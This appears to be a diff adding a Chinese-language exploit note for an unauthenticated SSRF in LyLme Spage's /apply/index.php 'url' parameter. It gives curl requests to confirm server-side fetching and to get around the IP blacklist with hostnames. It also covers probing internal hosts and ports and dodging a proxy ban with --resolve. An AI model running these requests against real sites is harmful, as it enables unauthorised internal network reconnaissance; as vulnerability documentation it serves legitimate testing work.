@@ -1,0 +1,33 @@
+# LyLme Spage /apply/index.php 未授权 SSRF 探测（get_head）
+
+## 原理
+站点收录申请页 `/apply/index.php` 的 `url` 参数被服务端 `get_head()` 抓取，回显 title/icon/description，无需任何登录。对纯 IP（如 http://127.0.0.1）有黑名单校验，但对域名形式的 URL 不校验 → 可用域名（内网主机名/解析到内网 IP 的域名）绕过黑名单继续探测内网。
+
+## 前置条件
+- 目标运行 LyLme Spage（六零导航页），v2.7.0 实测有效，同族版本大概率同病
+- 无需 Cookie/鉴权
+- 若平台代理出口被目标 ban（返回 "xxx is ban"），用 `--resolve` 直连目标真实 IP 绕过
+
+## 复现请求
+```bash
+# 1) 指纹/确认服务端抓取
+curl -s "https://TARGET/apply/index.php?url=https://www.baidu.com/"
+# 预期：{"code":200,"msg":"请求成功","title":"百度一下，你就知道","icon":"https://www.baidu.com/favicon.ico",...}
+
+# 2) 黑名单对照（证明有校验、可绕）
+curl -s "https://TARGET/apply/index.php?url=http://127.0.0.1:80/"
+# 预期：{"code":"-9","msg":"链接地址不合法"}
+
+# 3) 内网探测：用内网域名形式绕过黑名单，看 title/icon/description 差异或响应时间差做端口/存活探测
+curl -s "https://TARGET/apply/index.php?url=http://内网主机名:端口/"
+```
+
+## 判据
+- code=200 且 title 为目标页面标题 → 服务端确实发起请求并回显（SSRF 成立）
+- code=-9 "链接地址不合法" → 命中黑名单，换域名形式重试
+
+## 常见失败原因
+1. 走代理被目标 ban（"is ban"）→ curl --resolve 直连真实 IP
+2. 目标 CNAME 解析到 127.0.0.1（本地 hosts 劫持式域名）→ 需先找到真实站点域名/入口
+3. 传纯 IP 形式 URL 全被黑名单拦 → 改用域名/主机名形式
+4. 该点只回显 title/icon/description，非全响应回显；深度利用需配合内网可猜域名的服务
